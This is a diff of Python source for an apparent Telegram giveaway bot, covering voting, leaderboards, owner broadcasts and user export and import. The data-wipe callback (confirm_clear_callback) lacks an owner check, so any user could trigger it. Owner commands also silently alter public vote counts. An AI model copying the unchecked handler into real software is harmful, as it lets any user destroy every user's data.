+    giveaway = giveaways[giveaway_id]
+    if target_uid not in giveaway['users']:
+        await update.message.reply_text(f"<tg-emoji emoji-id='{EMOJI_ERROR}'>❌</tg-emoji> User not found!", parse_mode="HTML")
+        return
+    
+    old_votes = giveaway['vote_counts'].get(target_uid, 0)
+    
+    if action == "add":
+        giveaway['vote_counts'][target_uid] = old_votes + votes
+        msg = f"<tg-emoji emoji-id='{EMOJI_DIAMOND}'>💎</tg-emoji> Added +{votes} votes!"
+    else:
+        giveaway['vote_counts'][target_uid] = max(0, old_votes - votes)
+        msg = f"<tg-emoji emoji-id='{EMOJI_DIAMOND}'>💎</tg-emoji> Removed {votes} votes!"
+    
+    new_votes = giveaway['vote_counts'][target_uid]
+    trigger_save()
+    
+    await update_vote_button_in_channel_fast(context, giveaway_id, target_uid, new_votes)
+    
+    await update.message.reply_text(
+        f"{msg}\n<b>New Total:</b> {new_votes} votes",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup([[premium_button("BACK", callback_data=f"manage_{giveaway_id}", emoji_id=EMOJI_BACK, style=BUTTON_STYLE_PRIMARY)]])
+    )
+    
+    del context.user_data["vote_giveaway"]
+    del context.user_data["vote_action"]
+
+async def show_leaderboard(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    giveaway_id = query.data.split("_")[1]
+    giveaway = giveaways[giveaway_id]
+    
+    sorted_users = sorted(giveaway['vote_counts'].items(), key=lambda x: x[1], reverse=True)[:10]
+    
+    text = f"<b><tg-emoji emoji-id='{EMOJI_CALENDAR}'>🗓</tg-emoji> LEADERBOARD</b>\n\n"
+    if not sorted_users:
+        text += "<i>No votes yet.</i>"
+    else:
+        for idx, (uid, votes) in enumerate(sorted_users, 1):
+            name = giveaway['users'].get(uid, f"User {uid}")
+            text += f"<b>{idx}.</b> {name} - <b>{votes} votes</b>\n"
+    
+    await query.edit_message_text(
+        text=text,
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup([[premium_button("BACK", callback_data=f"manage_{giveaway_id}", emoji_id=EMOJI_BACK, style=BUTTON_STYLE_PRIMARY)]])
+    )
+
+async def end_giveaway(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    giveaway_id = query.data.split("_")[1]
+    await query.edit_message_text(
+        text=f"<b><tg-emoji emoji-id='{EMOJI_LOCK}'>⚠️</tg-emoji> End this giveaway?</b>",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup([
+            [premium_button("CONFIRM", callback_data=f"confirm_end_{giveaway_id}", emoji_id=EMOJI_CONFIRM, style=BUTTON_STYLE_DANGER)],
+            [premium_button("CANCEL", callback_data=f"manage_{giveaway_id}", emoji_id=EMOJI_CANCEL, style=BUTTON_STYLE_PRIMARY)]
+        ])
+    )
+
+async def confirm_end_giveaway(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    giveaway_id = query.data.split("_")[2]
+    giveaway = giveaways[giveaway_id]
+    
+    giveaway["ended"] = True
+    
+    sorted_users = sorted(giveaway['vote_counts'].items(), key=lambda x: x[1], reverse=True)
+    winner_text = "No participants."
+    if sorted_users:
+        w_uid, w_votes = sorted_users[0]
+        winner_text = f"🏆 <b>WINNER:</b> {giveaway['users'][w_uid]} with {w_votes} votes!"
+    
+    update_channel_history(
+        channel_identifier=giveaway.get("channel"),
+        channel_display=giveaway.get("channel_display"),
+        channel_id=giveaway.get("channel_id"),
+        user_id=giveaway.get("creator"),
+        user_name=giveaway.get("creator_name", "Unknown"),
+        action="end",
+        giveaway_id=giveaway_id
+    )
+    
+    trigger_save()
+    
+    if giveaway_id in vote_messages:
+        del vote_messages[giveaway_id]
+    
+    try:
+        await context.bot.send_message(
+            chat_id=giveaway['channel_id'],
+            text=f"💰 <b>GIVEAWAY ENDED!</b>\n\n{winner_text}",
+            parse_mode="HTML"
+        )
+    except: pass
+    
+    await query.edit_message_text(
+        text=f"✅ <b>Giveaway ended!</b>\n\n{winner_text}",
+        parse_mode="HTML"
+    )
+
+# ============================================================
+#  FAST VOTE HANDLER
+# ============================================================
+
+async def handle_vote(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    
+    parts = query.data.split("_")
+    giveaway_id = parts[1]
+    target_user_id = int(parts[2])
+    voter_id = query.from_user.id
+    
+    if giveaway_id not in giveaways:
+        await query.answer("❌ Giveaway not active!", show_alert=True)
+        return
+        
+    giveaway = giveaways[giveaway_id]
+    
+    if giveaway.get("ended"):
+        await query.answer("❌ This giveaway has ended!", show_alert=True)
+        return
+
+    try:
+        member = await context.bot.get_chat_member(
+            chat_id=giveaway['channel_id'], 
+            user_id=voter_id,
+            read_timeout=5,
+            write_timeout=5,
+            connect_timeout=5
+        )
+        if member.status in ['left', 'kicked']:
+            await query.answer("⚠️ Join channel first!", show_alert=True)
+            return
+    except:
+        await query.answer("⚠️ Join channel first!", show_alert=True)
+        return
+
+    if target_user_id not in giveaway["voted_users"]:
+        giveaway["voted_users"][target_user_id] = set()
+
+    if voter_id in giveaway["voted_users"][target_user_id]:
+        await query.answer("⚠️ Already voted!", show_alert=True)
+        return
+
+    giveaway["voted_users"][target_user_id].add(voter_id)
+    giveaway['vote_counts'][target_user_id] = giveaway['vote_counts'].get(target_user_id, 0) + 1
+    new_votes = giveaway['vote_counts'][target_user_id]
+    trigger_save()
+    
+    save_user(voter_id, query.from_user.username, query.from_user.first_name, None, "vote")
+    update_user_stats(voter_id, "vote")
+    
+    await update_vote_button_in_channel_fast(context, giveaway_id, target_user_id, new_votes)
+    
+    await query.answer("🎉 Vote recorded!", show_alert=False)
+
+# ============================================================
+#  BROADCAST FUNCTIONS
+# ============================================================
+
+async def broadcast_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    if not context.args:
+        await update.message.reply_text(
+            "<b>📢 BROADCAST SYSTEM</b>\n\n"
+            "Usage: <code>/broadcast &lt;message&gt;</code>\n\n"
+            "<b>Who will receive:</b>\n"
+            "✅ ALL users (everyone who ever interacted)\n\n"
+            "<b>Supported HTML Tags:</b>\n"
+            "<code>&lt;b&gt;bold&lt;/b&gt;</code>\n"
+            "<code>&lt;i&gt;italic&lt;/i&gt;</code>\n"
+            "<code>&lt;a href='URL'&gt;link&lt;/a&gt;</code>\n\n"
+            "Example: <code>/broadcast Hello everyone!</code>",
+            parse_mode="HTML"
+        )
+        return
+    
+    msg = ' '.join(context.args)
+    
+    if not all_users:
+        await update.message.reply_text("❌ No users found!", parse_mode="HTML")
+        return
+    
+    await update.message.reply_text(
+        f"🚀 <b>Broadcast started!</b>\n\n"
+        f"<b>Total Users:</b> <code>{len(all_users)}</code>\n\n"
+        f"This may take some time...",
+        parse_mode="HTML"
+    )
+    
+    success = 0
+    fail = 0
+    for uid in all_users.keys():
+        try:
+            await context.bot.send_message(chat_id=int(uid), text=msg, parse_mode="HTML", disable_web_page_preview=True)
+            success += 1
+        except:
+            fail += 1
+        await asyncio.sleep(0.05)
+    
+    await update.message.reply_text(
+        f"<b>✅ BROADCAST COMPLETED!</b>\n\n"
+        f"<b>✅ Sent:</b> <code>{success}</code>\n"
+        f"<b>❌ Failed:</b> <code>{fail}</code>\n"
+        f"<b>📊 Total:</b> <code>{len(all_users)}</code>",
+        parse_mode="HTML"
+    )
+
+async def bc_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    if not context.args:
+        await update.message.reply_text(
+            "<b>📢 BROADCAST TO CHANNELS</b>\n\n"
+            "Usage: <code>/bc &lt;message&gt;</code>\n\n"
+            "<b>Who will receive:</b>\n"
+            "✅ ALL channels where giveaway was ever created\n\n"
+            "Example: <code>/bc Hello channels!</code>",
+            parse_mode="HTML"
+        )
+        return
+    
+    msg = ' '.join(context.args)
+    
+    channels_to_send = {}
+    for gid, gdata in giveaways.items():
+        channel_id = gdata.get('channel_id')
+        channel_name = gdata.get('channel_display', gdata.get('channel', 'Unknown'))
+        if channel_id and channel_id not in channels_to_send:
+            channels_to_send[channel_id] = channel_name
+    
+    if not channels_to_send:
+        await update.message.reply_text("❌ No channels found! Create a giveaway first.", parse_mode="HTML")
+        return
+    
+    await update.message.reply_text(
+        f"🚀 <b>Broadcasting to {len(channels_to_send)} channels...</b>\n\n"
+        f"This may take some time...",
+        parse_mode="HTML"
+    )
+    
+    success = 0
+    fail = 0
+    for channel_id, channel_name in channels_to_send.items():
+        try:
+            await context.bot.send_message(
+                chat_id=channel_id,
+                text=msg,
+                parse_mode="HTML",
+                disable_web_page_preview=True
+            )
+            success += 1
+        except Exception as e:
+            logger.error(f"Failed to send to {channel_name} ({channel_id}): {e}")
+            fail += 1
+        await asyncio.sleep(0.5)
+    
+    await update.message.reply_text(
+        f"<b>✅ BROADCAST COMPLETED!</b>\n\n"
+        f"<b>✅ Sent:</b> <code>{success}</code>\n"
+        f"<b>❌ Failed:</b> <code>{fail}</code>\n"
+        f"<b>📊 Total:</b> <code>{len(channels_to_send)}</code>",
+        parse_mode="HTML"
+    )
+
+async def ball_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    if not context.args:
+        await update.message.reply_text(
+            "<b>📢 GLOBAL BROADCAST</b>\n\n"
+            "Usage: <code>/ball &lt;message&gt;</code>\n\n"
+            "<b>Who will receive:</b>\n"
+            "✅ ALL users\n"
+            "✅ ALL channels\n\n"
+            "Example: <code>/ball Hello everyone!</code>",
+            parse_mode="HTML"
+        )
+        return
+    
+    msg = ' '.join(context.args)
+    
+    await update.message.reply_text(
+        f"🚀 <b>Global broadcast started!</b>\n\n"
+        f"<b>👥 Users:</b> <code>{len(all_users)}</code>\n"
+        f"<b>📺 Channels:</b> (calculating...)\n\n"
+        f"This may take some time...",
+        parse_mode="HTML"
+    )
+    
+    user_success = 0
+    for uid in all_users.keys():
+        try:
+            await context.bot.send_message(chat_id=int(uid), text=msg, parse_mode="HTML", disable_web_page_preview=True)
+            user_success += 1
+        except:
+            pass
+        await asyncio.sleep(0.05)
+    
+    channels_to_send = {}
+    for gid, gdata in giveaways.items():
+        channel_id = gdata.get('channel_id')
+        if channel_id and channel_id not in channels_to_send:
+            channels_to_send[channel_id] = gdata.get('channel_display', gdata.get('channel', 'Unknown'))
+    
+    channel_success = 0
+    for channel_id, channel_name in channels_to_send.items():
+        try:
+            await context.bot.send_message(
+                chat_id=channel_id,
+                text=msg,
+                parse_mode="HTML",
+                disable_web_page_preview=True
+            )
+            channel_success += 1
+        except:
+            pass
+        await asyncio.sleep(0.5)
+    
+    await update.message.reply_text(
+        f"<b>✅ GLOBAL BROADCAST COMPLETED!</b>\n\n"
+        f"<b>👥 Users:</b>\n"
+        f"   ✅ Sent: <code>{user_success}</code>\n"
+        f"   📊 Total: <code>{len(all_users)}</code>\n\n"
+        f"<b>📺 Channels:</b>\n"
+        f"   ✅ Sent: <code>{channel_success}</code>\n"
+        f"   📊 Total: <code>{len(channels_to_send)}</code>",
+        parse_mode="HTML"
+    )
+
+# ============================================================
+#  ADMIN COMMANDS
+# ============================================================
+
+async def admin_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    text = """
+<b>👑 ADMIN COMMANDS</b>
+
+<b>📢 BROADCAST</b>
+<code>/broadcast &lt;msg&gt;</code> - Send to ALL users
+<code>/bc &lt;msg&gt;</code> - Send to ALL channels
+<code>/ball &lt;msg&gt;</code> - Send to ALL users + ALL channels
+
+<b>📊 STATISTICS</b>
+<code>/stats</code> - Bot statistics
+<code>/users</code> - Recent users list
+<code>/channels</code> - Channel history
+
+<b>💾 BACKUP & SETTINGS</b>
+<code>/backup</code> - Manual backup
+<code>/settings</code> - Bot settings
+<code>/testnotify</code> - Test notification
+<code>/clear</code> - Delete all data
+
+<b>📤 EXPORT/IMPORT USERS</b>
+<code>/export</code> - Export users (JSON/CSV)
+<code>/import</code> - Import users from JSON file
+
+<b>🎁 GIVEAWAY MANAGEMENT</b>
+<code>/g_management &lt;id&gt;</code> - Open giveaway panel
+<code>/add_vote &lt;id&gt; &lt;user_id&gt; &lt;votes&gt;</code> - Add votes
+<code>/remove_vote &lt;id&gt; &lt;user_id&gt; &lt;votes&gt;</code> - Remove votes
+"""
+    await update.message.reply_text(text, parse_mode="HTML")
+
+async def stats_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    active = sum(1 for g in giveaways.values() if not g.get("ended", False))
+    participants = sum(len(g.get("users", {})) for g in giveaways.values())
+    votes = sum(sum(g.get("vote_counts", {}).values()) for g in giveaways.values())
+    
+    unique_channels = set()
+    for gid, gdata in giveaways.items():
+        channel_id = gdata.get('channel_id')
+        if channel_id:
+            unique_channels.add(channel_id)
+    
+    text = (
+        f"<b>📊 BOT STATISTICS</b>\n\n"
+        f"<b>👥 Total Users:</b> <code>{len(all_users)}</code>\n"
+        f"<b>🎁 Total Giveaways:</b> <code>{len(giveaways)}</code>\n"
+        f"<b>🟢 Active:</b> <code>{active}</code>\n"
+        f"<b>📺 Channels Used:</b> <code>{len(unique_channels)}</code>\n"
+        f"<b>👤 Participants:</b> <code>{participants}</code>\n"
+        f"<b>🗳️ Votes:</b> <code>{votes}</code>\n"
+        f"<b>📢 Required Channels:</b> <code>{len(get_all_required_channels())}</code>"
+    )
+    await update.message.reply_text(text, parse_mode="HTML")
+
+async def users_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    users_list = list(all_users.values())[-15:]
+    users_list.reverse()
+    text = "<b>👥 RECENT USERS</b>\n\n"
+    for u in users_list:
+        source = u.get('source', '?')
+        source_icon = "✅" if source in ["/start", "join"] else "❌"
+        text += f"<b>👤 {u.get('first_name', 'Unknown')}</b>\n   🆔 <code>{u.get('user_id')}</code>\n   📍 {source} {source_icon}\n\n"
+    text += f"\n<b>Total Users:</b> <code>{len(all_users)}</code>"
+    await update.message.reply_text(text, parse_mode="HTML")
+
+async def channels_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    text = f"<b>📺 CHANNEL GIVEAWAY HISTORY</b>\n\n"
+    
+    text += "<b>🟢 ACTIVE GIVEAWAYS</b>\n"
+    text += "<code>─────────────────</code>\n"
+    active_found = False
+    
+    for ch_key, ch_data in channel_history.items():
+        active_giveaways = [g for g in ch_data.get("giveaways", []) if g.get("status") == "active"]
+        if active_giveaways:
+            active_found = True
+            text += f"\n<b>📢 {ch_data.get('channel_display', 'Unknown')}</b>\n"
+            text += f"   🔍 Type: <code>{ch_data.get('type', 'unknown').upper()}</code>\n"
+            text += f"   🆔 ID: <code>{ch_data.get('channel_id', 'N/A')}</code>\n"
+            text += f"   👤 Owner: {ch_data.get('created_by_name', 'Unknown')}\n"
+            for g in active_giveaways:
+                text += f"      • ID: <code>{g.get('giveaway_id', 'N/A')}</code>\n"
+                text += f"        📅 Created: {g.get('created_at', '')[:10]}\n"
+    
+    if not active_found:
+        text += "<i>No active giveaways</i>\n"
+    
+    text += "\n<b>🔴 GIVEAWAY HISTORY</b>\n"
+    text += "<code>─────────────────</code>\n"
+    ended_found = False
+    
+    for ch_key, ch_data in list(channel_history.items())[-10:]:
+        ended_giveaways = [g for g in ch_data.get("giveaways", []) if g.get("status") == "ended"]
+        if ended_giveaways:
+            ended_found = True
+            text += f"\n<b>📢 {ch_data.get('channel_display', 'Unknown')}</b>\n"
+            text += f"   🔍 Type: <code>{ch_data.get('type', 'unknown').upper()}</code>\n"
+            text += f"   🆔 ID: <code>{ch_data.get('channel_id', 'N/A')}</code>\n"
+            text += f"   👤 Owner: {ch_data.get('created_by_name', 'Unknown')}\n"
+            text += f"   🎁 Total: <code>{ch_data.get('total_giveaways', 0)}</code> giveaways\n"
+    
+    if not ended_found:
+        text += "<i>No giveaway history yet</i>\n"
+    
+    await update.message.reply_text(text, parse_mode="HTML")
+
+async def backup_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    save_data()
+    await update.message.reply_text(
+        f"<b>✅ BACKUP CREATED!</b>\n\n"
+        f"<b>💾 File:</b> <code>{DATA_FILE}</code>\n"
+        f"<b>👥 Users:</b> <code>{len(all_users)}</code>\n"
+        f"<b>🎁 Giveaways:</b> <code>{len(giveaways)}</code>\n"
+        f"<b>📢 Required Channels:</b> <code>{len(get_all_required_channels())}</code>",
+        parse_mode="HTML"
+    )
+
+async def settings_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    await update.message.reply_text(
+        f"<b>⚙️ SETTINGS</b>\n\n"
+        f"<b>Bot:</b> @{BOT_USERNAME}\n"
+        f"<b>Owner:</b> <code>{OWNER_ID}</code>\n"
+        f"<b>Auto Save:</b> ✅\n"
+        f"<b>Data File:</b> <code>{DATA_FILE}</code>",
+        parse_mode="HTML"
+    )
+
+async def testnotify_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    await send_notification_to_owner(context, "🔔 TEST", "Test notification successful!\n\nAll systems are working.")
+    await update.message.reply_text("✅ Test notification sent!", parse_mode="HTML")
+
+async def clear_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    keyboard = InlineKeyboardMarkup([[
+        InlineKeyboardButton("✅ CONFIRM", callback_data="confirm_clear", style=BUTTON_STYLE_DANGER),
+        InlineKeyboardButton("❌ CANCEL", callback_data="main_menu", style=BUTTON_STYLE_PRIMARY)
+    ]])
+    
+    await update.message.reply_text(
+        f"<b>⚠️ Clear ALL data?</b>\n\nThis will delete {len(all_users)} users and {len(giveaways)} giveaways!\n\n<b>Permanent channels will remain.</b>",
+        parse_mode="HTML",
+        reply_markup=keyboard
+    )
+
+async def confirm_clear_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    
+    global giveaways, all_users, channel_history, vote_messages
+    giveaways = {}
+    all_users = {}
+    channel_history = {}
+    vote_messages = {}
+    save_data()
+    
+    await query.edit_message_text("✅ All data cleared!\n\nPermanent channels remain.", parse_mode="HTML")
+
+async def g_management_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    if not context.args:
+        await update.message.reply_text("❌ Usage: /g_management <giveaway_id>")
+        return
+    
+    giveaway_id = context.args[0]
+    if giveaway_id not in giveaways:
+        await update.message.reply_text(f"❌ Giveaway '{giveaway_id}' not found!")
+        return
+    
+    giveaway = giveaways[giveaway_id]
+    status = "🟢 ACTIVE" if not giveaway.get("ended") else "🔴 ENDED"
+    
+    keyboard = [
+        [premium_button("ADD VOTES", callback_data=f"addvotes_{giveaway_id}", emoji_id=EMOJI_ADD_VOTES, style=BUTTON_STYLE_PRIMARY),
+         premium_button("REMOVE VOTES", callback_data=f"removevotes_{giveaway_id}", emoji_id=EMOJI_REMOVE_VOTES, style=BUTTON_STYLE_DANGER)],
+        [premium_button("LEADERBOARD", callback_data=f"leaderboard_{giveaway_id}", emoji_id=EMOJI_LEADERBOARD, style=BUTTON_STYLE_PRIMARY)],
+        [premium_button("END GIVEAWAY", callback_data=f"endgiveaway_{giveaway_id}", emoji_id=EMOJI_END_GIVEAWAY, style=BUTTON_STYLE_DANGER)]
+    ]
+    
+    await update.message.reply_text(
+        text=f"<b>MANAGEMENT PANEL</b>\n\nID: <code>{giveaway_id}</code>\nStatus: {status}\nChannel: {giveaway.get('channel_display')}",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup(keyboard)
+    )
+
+async def add_vote_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    if len(context.args) != 3:
+        await update.message.reply_text("❌ Usage: /add_vote <giveaway_id> <user_id> <votes>")
+        return
+    
+    giveaway_id = context.args[0]
+    target_uid = int(context.args[1])
+    votes = int(context.args[2])
+    
+    if giveaway_id not in giveaways:
+        await update.message.reply_text("❌ Giveaway not found!")
+        return
+    
+    giveaway = giveaways[giveaway_id]
+    if target_uid not in giveaway['users']:
+        await update.message.reply_text("❌ User not found!")
+        return
+    
+    giveaway['vote_counts'][target_uid] = giveaway['vote_counts'].get(target_uid, 0) + votes
+    trigger_save()
+    
+    await update_vote_button_in_channel_fast(context, giveaway_id, target_uid, giveaway['vote_counts'][target_uid])
+    await update.message.reply_text(f"✅ Added +{votes} votes!\nNew total: {giveaway['vote_counts'][target_uid]}")
+
+async def remove_vote_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    if len(context.args) != 3:
+        await update.message.reply_text("❌ Usage: /remove_vote <giveaway_id> <user_id> <votes>")
+        return
+    
+    giveaway_id = context.args[0]
+    target_uid = int(context.args[1])
+    votes = int(context.args[2])
+    
+    if giveaway_id not in giveaways:
+        await update.message.reply_text("❌ Giveaway not found!")
+        return
+    
+    giveaway = giveaways[giveaway_id]
+    if target_uid not in giveaway['users']:
+        await update.message.reply_text("❌ User not found!")
+        return
+    
+    giveaway['vote_counts'][target_uid] = max(0, giveaway['vote_counts'].get(target_uid, 0) - votes)
+    trigger_save()
+    
+    await update_vote_button_in_channel_fast(context, giveaway_id, target_uid, giveaway['vote_counts'][target_uid])
+    await update.message.reply_text(f"✅ Removed {votes} votes!\nNew total: {giveaway['vote_counts'][target_uid]}")
+
+# ============================================================
+#  EXPORT USERS
+# ============================================================
+
+async def export_users_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    if not all_users:
+        await update.message.reply_text("❌ No users to export!", parse_mode="HTML")
+        return
+    
+    keyboard = [
+        [premium_button("📄 EXPORT JSON", callback_data="export_json", emoji_id=EMOJI_EXPORT, style=BUTTON_STYLE_PRIMARY)],
+        [premium_button("📊 EXPORT CSV", callback_data="export_csv", emoji_id=EMOJI_EXPORT, style=BUTTON_STYLE_PRIMARY)]
+    ]
+    
+    await update.message.reply_text(
+        f"<b><tg-emoji emoji-id='{EMOJI_EXPORT}'>📤</tg-emoji> EXPORT USERS</b>\n\n"
+        f"<b>Total Users:</b> <code>{len(all_users)}</code>\n\n"
+        f"Select export format:",
+        parse_mode="HTML",
+        reply_markup=InlineKeyboardMarkup(keyboard)
+    )
+
+async def export_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    
+    user_id = query.from_user.id
+    if not is_owner(user_id):
+        await query.edit_message_text("❌ You are not the owner!")
+        return
+    
+    data = query.data
+    
+    if data == "export_json":
+        try:
+            json_data = json.dumps(all_users, indent=2, ensure_ascii=False)
+            json_bytes = json_data.encode('utf-8')
+            
+            await context.bot.send_document(
+                chat_id=user_id,
+                document=io.BytesIO(json_bytes),
+                filename=f"users_export_{datetime.now().strftime('%Y%m%d_%H%M%S')}.json",
+                caption=f"✅ Exported {len(all_users)} users"
+            )
+            await query.edit_message_text("✅ <b>Export sent!</b>", parse_mode="HTML")
+            
+        except Exception as e:
+            await query.edit_message_text(f"❌ Error: {str(e)[:100]}", parse_mode="HTML")
+    
+    elif data == "export_csv":
+        try:
+            csv_output = io.StringIO()
+            csv_writer = csv.writer(csv_output)
+            
+            headers = ['user_id', 'username', 'first_name', 'last_name', 'joined_at', 'last_active', 'source', 'total_votes_given', 'total_giveaways_joined']
+            csv_writer.writerow(headers)
+            
+            for uid, user_data in all_users.items():
+                row = [
+                    user_data.get('user_id', ''),
+                    user_data.get('username', ''),
+                    user_data.get('first_name', ''),
+                    user_data.get('last_name', ''),
+                    user_data.get('joined_at', ''),
+                    user_data.get('last_active', ''),
+                    user_data.get('source', ''),
+                    user_data.get('total_votes_given', 0),
+                    user_data.get('total_giveaways_joined', 0)
+                ]
+                csv_writer.writerow(row)
+            
+            csv_bytes = csv_output.getvalue().encode('utf-8')
+            
+            await context.bot.send_document(
+                chat_id=user_id,
+                document=io.BytesIO(csv_bytes),
+                filename=f"users_export_{datetime.now().strftime('%Y%m%d_%H%M%S')}.csv",
+                caption=f"✅ Exported {len(all_users)} users"
+            )
+            await query.edit_message_text("✅ <b>Export sent!</b>", parse_mode="HTML")
+            
+            csv_output.close()
+            
+        except Exception as e:
+            await query.edit_message_text(f"❌ Error: {str(e)[:100]}", parse_mode="HTML")
+
+# ============================================================
+#  IMPORT USERS
+# ============================================================
+
+async def import_users_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not is_owner(user_id):
+        await update.message.reply_text("❌ You are not the owner!")
+        return
+    
+    ADMIN_SESSIONS[user_id] = {"step": "import_users"}
+    
+    await update.message.reply_text(
+        f"<b><tg-emoji emoji-id='{EMOJI_IMPORT}'>📥</tg-emoji> IMPORT USERS</b>\n\n"
+        f"Send me a JSON file with users data.\n\n"
+        f"<i>Send /cancel to cancel.</i>",
+        parse_mode="HTML"
+    )
+
+async def process_import_users(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    
+    if user_id not in ADMIN_SESSIONS or ADMIN_SESSIONS[user_id].get("step") != "import_users":
+        return
+    
+    if update.message.text and update.message.text == "/cancel":
+        del ADMIN_SESSIONS[user_id]
+        await update.message.reply_text("✅ <b>Import cancelled!</b>", parse_mode="HTML")
+        return
+    
+    if not update.message.document:
+        await update.message.reply_text("❌ Please send a JSON file!", parse_mode="HTML")
+        return
+    
+    document = update.message.document
+    
+    if not document.file_name.endswith('.json'):
+        await update.message.reply_text("❌ Please send a JSON file (.json)!", parse_mode="HTML")
+        return
+    
+    try:
+        file = await context.bot.get_file(document.file_id)
+        file_content = await file.download_as_bytearray()
+        
+        imported_users = json.loads(file_content)
+        
+        if not isinstance(imported_users, dict):
+            await update.message.reply_text("❌ Invalid JSON format!", parse_mode="HTML")
+            return
+        
+        imported_count = 0
+        for uid, user_data in imported_users.items():
+            if isinstance(user_data, dict) and 'user_id' in user_data:
+                all_users[str(user_data['user_id'])] = user_data
+                imported_count += 1
+        
+        trigger_save()
+        
+        del ADMIN_SESSIONS[user_id]
+        
+        await update.message.reply_text(
+            f"✅ <b>Import Successful!</b>\n\n"
+            f"<b>Imported:</b> <code>{imported_count}</code> users\n"
+            f"<b>Total Users:</b> <code>{len(all_users)}</code>",
+            parse_mode="HTML"
+        )
+        
+    except Exception as e:
+        await update.message.reply_text(
+            f"❌ <b>Error importing!</b>\n\n<i>Error: {str(e)[:100]}</i>",
+            parse_mode="HTML"
+        )
+
+# ============================================================
+#  MAIN MENU
+# ============================================================
+
+async def main_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    
+    keyboard = [
+        [premium_button("CONNECT", url=f"https://t.me/{BOT_USERNAME}?startchannel=true&admin=post_messages", emoji_id=EMOJI_CONNECT, style=BUTTON_STYLE_SUCCESS)],
+        [premium_button("CREATE", callback_data="create_giveaway", emoji_id=EMOJI_CREATE, style=BUTTON_STYLE_PRIMARY),
+         premium_button("MANAGE", callback_data="my_giveaways", emoji_id=EMOJI_MANAGE, style=BUTTON_STYLE_PRIMARY)]
+    ]
+    
+    await query.edit_message_text(text="<b>🌐 MAIN MENU</b>", parse_mode="HTML", reply_markup=InlineKeyboardMarkup(keyboard))
+
+# ============================================================
+#  BUTTON ROUTER
+# ============================================================
+
+async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    data = query.data
+    logger.info(f"Button: {data}")
+    
+    if data == "confirm_clear":
+        await confirm_clear_callback(update, context)
+    elif data.startswith("check_join_"):
+        await check_join_callback(update, context)
+    elif data == "create_giveaway":
+        await create_giveaway_flow(update, context)
+    elif data == "cancel_creation":
+        await cancel_creation(update, context)
+    elif data == "my_giveaways":
+        await my_giveaways(update, context)
+    elif data == "main_menu":
+        await main_menu(update, context)
+    elif data.startswith("manage_"):
+        await manage_giveaway(update, context)
+    elif data.startswith("addvotes_"):
+        await add_votes_flow(update, context)
+    elif data.startswith("removevotes_"):
+        await remove_votes_flow(update, context)
+    elif data.startswith("leaderboard_"):
+        await show_leaderboard(update, context)
+    elif data.startswith("endgiveaway_"):
+        await end_giveaway(update, context)
+    elif data.startswith("confirm_end_"):
+        await confirm_end_giveaway(update, context)
+    elif data.startswith("join_"):
+        await handle_join(update, context)
+    elif data.startswith("vote_"):
+        await handle_vote(update, context)
+    elif data in ["export_json", "export_csv"]:
+        await export_callback(update, context)
+
+# ============================================================
